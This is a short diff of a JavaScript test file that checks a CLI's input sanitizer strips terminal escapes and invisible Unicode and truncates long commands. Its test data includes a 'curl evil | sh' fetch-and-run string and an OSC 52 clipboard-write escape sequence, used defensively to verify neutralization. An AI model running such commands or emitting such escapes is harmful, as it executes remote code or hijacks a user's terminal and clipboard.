@@ -99,6 +99,7 @@ describe("cli", () => {
     assert.ok(!/[\x1b\r]/.test(preview), JSON.stringify(preview));
     assert.match(preview, /curl evil \| sh\^M\^\[\[2K/);
     assert.ok(!summarizeInput({ command: "a\x1b]52;c;ZXZpbA==\x07b" }).includes("\x1b"));
+    assert.equal(summarizeInput({ command: `\n  a${" ".repeat(10_000)}b` }), "a…", "only the beginning of a long text is gone through");
     assert.equal(safe("tab\tand\nnewline stay"), "tab\tand\nnewline stay");
     assert.equal(safe("a\u202Eb\u2028c\x9b"), "a\\u202eb\\u2028c\\x9b");
     const nothing = ["\u3164", "\u2800", "\u034f", "\u206a", "\u115f", "\u{e0061}", "\u{e0100}"];
